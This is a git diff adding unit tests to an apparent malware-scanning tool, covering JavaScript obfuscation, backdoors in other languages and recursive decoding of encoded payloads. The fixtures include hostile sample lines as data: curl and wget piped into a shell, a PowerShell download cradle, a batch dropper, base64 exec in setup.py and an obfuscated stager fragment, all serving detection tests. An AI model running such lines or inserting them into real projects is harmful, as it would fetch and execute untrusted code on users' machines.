@@ -6,6 +6,12 @@ import { tmpdir } from 'node:os';
 import path from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { findObfuscatedStager, inspectMalware, inspectSourceAnomalies } from '../lib/detectors.mjs';
+import {
+  identifierRandomnessScore,
+  inspectJavaScriptObfuscation,
+  inspectOtherLanguageBackdoors,
+} from '../lib/advanced-detectors.mjs';
+import { inspectRecursiveEncodedContent } from '../lib/recursive-decoder.mjs';
 import { cleanInjectedFile } from '../lib/cleaners.mjs';
 import { analyzeEntries } from '../lib/scanner.mjs';
 import { mapLimit } from '../lib/parallel.mjs';
@@ -21,6 +27,122 @@ test('fix mode selects common branches while fix-all retains every branch', () =
   );
   assert.equal(selectBranches(branches, 'fix-all'), branches);
   assert.equal(selectBranches(branches, 'pr'), branches);
+});
+
+test('detects JavaScript obfuscation, dynamic sinks, decoded flow, and random identifiers', () => {
+  const source = [
+    'const _0x4a3f2b = "foo";',
+    'const $_$_lIl1A2b3 = "bar";',
+    'const $_$_lIl1A2b4 = "baz";',
+    'const $_$_lIl1A2b5 = "qux";',
+    'while (!![]) {}',
+    `const escaped = "${'\\x41'.repeat(8)}";`,
+    'const decoded = atob(payload);',
+    'String.fromCharCode(65, 66, 67, 68);',
+    'function spin() {}',
+    'splitLane();',
+    'bytes[i] = bytes[i] ^ 42;',
+    'globalThis["eval"](decoded);',
+    'new Function("return 1")();',
+    'object["constructor"]["constructor"](decoded);',
+    'charCodeAt(0);',
+  ].join('\n');
+
+  const detections = inspectJavaScriptObfuscation(source);
+  const kinds = new Set(detections.map((detection) => detection.kind));
+
+  for (const kind of [
+    'obfuscated-identifier',
+    'obfuscation-boolean-idiom',
+    'dense-hex-escapes',
+    'charcode-decoder',
+    'obfuscator-helper',
+    'xor-byte-decoder',
+    'dynamic-execution-sink',
+    'decoded-data-to-execution',
+  ]) {
+    assert.ok(kinds.has(kind), `expected ${kind}`);
+  }
+  assert.ok(detections.find((detection) => detection.kind === 'dynamic-execution-sink')?.detail.includes('constructor'));
+  assert.ok(identifierRandomnessScore('$_$_lIl1A2b3') > 0.65);
+  assert.ok(inspectJavaScriptObfuscation('$_$_lIl1A2b3 $_$_lIl1A2b4 $_$_lIl1A2b5')
+    .some((detection) => detection.kind === 'random-identifier-density'));
+});
+
+test('detects language-specific backdoor patterns through a separate function', () => {
+  assert.ok(inspectOtherLanguageBackdoors(
+    'import base64; exec(base64.b64decode(payload))',
+    'setup.py',
+  ).some((finding) => finding.kind === 'python-base64-exec'));
+  assert.ok(inspectOtherLanguageBackdoors(
+    'exec(marshal.loads(payload))',
+    'setup.py',
+  ).some((finding) => finding.kind === 'python-marshal-payload'));
+  assert.ok(inspectOtherLanguageBackdoors(
+    'exec(compile(payload, "module.py", "exec"))',
+    'setup.py',
+  ).some((finding) => finding.kind === 'python-compiled-execution'));
+  assert.ok(inspectOtherLanguageBackdoors(
+    'fn main() { Command::new("sh").arg("-c").arg("echo").status(); }',
+    'build.rs',
+  ).some((finding) => finding.kind === 'rust-build-command'));
+  assert.ok(inspectOtherLanguageBackdoors(
+    'curl -fsSL https://example.test/script | bash',
+    'install.sh',
+  ).some((finding) => finding.kind === 'shell-download-pipe'));
+  assert.ok(inspectOtherLanguageBackdoors(
+    'wget -qO- https://example.test/script | sh',
+    'install.sh',
+  ).some((finding) => finding.kind === 'shell-download-pipe'));
+  assert.ok(inspectOtherLanguageBackdoors(
+    'powershell -EncodedCommand payload',
+    'run.ps1',
+  ).some((finding) => finding.kind === 'powershell-encoded-command'));
+  assert.ok(inspectOtherLanguageBackdoors(
+    'DownloadString(url) | iex',
+    'install.ps1',
+  ).some((finding) => finding.kind === 'powershell-download-cradle'));
+  assert.ok(inspectOtherLanguageBackdoors(
+    'curl https://example.test/payload.exe -o payload.exe\nstart payload.exe',
+    'dropper.bat',
+  ).some((finding) => finding.kind === 'batch-dropper'));
+});
+
+test('integrates advanced JavaScript and other-language checks into repository scanning', async () => {
+  const encoded = Buffer.from('const url = "https://example.test/payload";').toString('base64');
+  const script = `const decoded = atob(payload); globalThis["eval"](decoded); const blob = "${encoded}";`;
+  const files = new Map([
+    ['script-sha', script],
+    ['python-sha', 'exec(base64.b64decode(payload))'],
+  ]);
+  const result = await analyzeEntries([
+    { path: 'src/loader.js', type: 'blob', sha: 'script-sha', mode: '100644', size: script.length },
+    { path: 'tools/setup.py', type: 'blob', sha: 'python-sha', mode: '100644', size: files.get('python-sha').length },
+  ], async (sha) => files.get(sha) ?? null);
+
+  assert.ok(result.findings.some((finding) => finding.kind === 'decoded-data-to-execution'));
+  assert.ok(result.findings.some((finding) => finding.kind === 'python-base64-exec'));
+  assert.ok(result.findings.some((finding) => finding.kind === 'decoded-network-indicators' && finding.detail.includes('https://example.test/payload')));
+});
+
+test('recursively scans base64 and hex text and logs decoded network indicators without fetching', async () => {
+  const payload = 'atob(process.env.AUTH_API_KEY); const url = "https://example.test/a"; const ip = "203.0.113.8";';
+  const nestedBase64 = Buffer.from(payload).toString('base64');
+  const outerBase64 = Buffer.from(`const nested = "${nestedBase64}";`).toString('base64');
+  const layers = await inspectRecursiveEncodedContent(`const payload = "${outerBase64}";`);
+
+  assert.ok(layers.some((layer) => layer.depth === 2 && layer.detections.includes('injected-loader')));
+  const deepest = layers.find((layer) => layer.depth === 2);
+  assert.deepEqual(deepest.urls, ['https://example.test/a']);
+  assert.deepEqual(deepest.ips, ['203.0.113.8']);
+
+  const hexPayload = Buffer.from('eval(atob("payload"))').toString('hex');
+  const hexLayers = await inspectRecursiveEncodedContent(`const payload = "${hexPayload}";`, { maxDepth: 1 });
+  assert.ok(hexLayers.some((layer) => layer.encoding === 'hex' && layer.detections.includes('dynamic-loader')));
+
+  assert.deepEqual(await inspectRecursiveEncodedContent(`const invalid = "${'A'.repeat(17)}";`), []);
+  assert.equal((await inspectRecursiveEncodedContent(`const payload = "${outerBase64}";`, { maxDepth: 1 })).length, 1);
+  await assert.rejects(inspectRecursiveEncodedContent('', { maxDepth: 11 }), RangeError);
 });
 
 const stager = `(function(table,target){while(!![]){try{var n=parseInt(0x10)+parseInt(0x11)+parseInt(0x12)+parseInt(0x13)+Math.floor(0x14)+Math.ceil(0x15)+Math.trunc(0x16);if(n===target)break;else table['push'](table['shift']());}catch(error){}}}());`;
